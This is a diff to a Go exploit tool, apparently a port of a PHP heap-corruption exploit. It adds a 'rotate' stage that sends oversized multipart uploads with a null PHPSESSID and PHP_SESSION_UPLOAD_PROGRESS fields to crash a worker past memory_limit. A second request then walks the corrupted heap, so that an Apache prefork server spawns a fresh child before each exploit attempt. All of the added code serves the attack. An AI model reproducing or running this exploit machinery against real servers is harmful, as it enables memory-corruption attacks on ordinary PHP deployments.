@@ -46,6 +46,9 @@ type config struct {
 	bcount   int
 	flen     int
 	afields      int
+	rotFields    int
+	rotVal       int
+	rotate       bool
 	aval         int
 	afile        int
 	asid         string
@@ -88,6 +91,34 @@ func buildMultipart(parts []part, boundary string) string {
 	}
 	b.WriteString("--" + boundary + "--\r\n")
 	return b.String()
+}
+
+// buildRotate mirrors Exploit.rotate: 1001 3000-byte fields push the worker
+// past memory_limit so it aborts after sending its headers, and the short
+// second request walks the corrupted heap during pre-RINIT cleanup. Together
+// they make prefork fork a virgin child, whose heap has never seen a session.
+func buildRotate(c config) string {
+	v := strings.Repeat("V", c.rotVal)
+	parts := make([]part, 0, c.rotFields+4)
+	for i := 0; i < c.rotFields; i++ {
+		parts = append(parts, part{name: fmt.Sprintf("f%04d", i)[:5], data: []byte(v)})
+	}
+	parts = append(parts,
+		part{name: "PHPSESSID", data: []byte("\x00")},
+		part{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte(c.progVal)},
+		part{name: "f", filename: "a.txt", data: []byte(strings.Repeat("A", c.afile))},
+		part{name: "big", data: []byte(strings.Repeat("B", c.hugeMB*1024*1024))},
+	)
+	return buildMultipart(parts, strings.Repeat("S", 17))
+}
+
+// buildRotateB is the second half of the rotation: the session fields with no
+// file part, on its own boundary.
+func buildRotateB(c config) string {
+	return buildMultipart([]part{
+		{name: "PHPSESSID", data: []byte(c.sid)},
+		{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte(c.progVal)},
+	}, "BNDRY12345")
 }
 
 // buildA mirrors Exploit.rotate/stage1's priming request: 1001 one-byte
@@ -405,6 +436,9 @@ func main() {
 	flag.IntVar(&c.bcount, "bcount", 1, "B requests to send after each A")
 	flag.IntVar(&c.flen, "flen", 48, "filler value length in B")
 	flag.IntVar(&c.afields, "afields", 1001, "number of pNNNN fields in A")
+	flag.BoolVar(&c.rotate, "rotate", false, "abort the worker and let prefork fork a virgin child before each attempt")
+	flag.IntVar(&c.rotFields, "rotfields", 1001, "rotation request: field count")
+	flag.IntVar(&c.rotVal, "rotval", 3000, "rotation request: field value length")
 	flag.IntVar(&c.aval, "aval", 1, "A field value length")
 	flag.IntVar(&c.afile, "afile", 64, "A uploaded file part size")
 	flag.IntVar(&c.acount, "acount", 1, "A priming requests to send before B")
@@ -436,6 +470,18 @@ func main() {
 	}
 
 	for attempt := 1; attempt <= c.retries; attempt++ {
+		if c.rotate {
+			if _, err := post(c, buildRotate(c), strings.Repeat("S", 17), c.asidhdr); err != nil {
+				fmt.Printf("attempt %d: rotate: %v\n", attempt, err)
+			}
+			time.Sleep(300 * time.Millisecond)
+			rc := c
+			rc.query = makeQuery(c)
+			if _, err := post(rc, buildRotateB(c), "BNDRY12345", c.sidhdr); err != nil {
+				fmt.Printf("attempt %d: rotate2: %v\n", attempt, err)
+			}
+			time.Sleep(500 * time.Millisecond)
+		}
 		if c.baFirst && !*ka {
 			bc := c
 			bc.query = makeQuery(c)
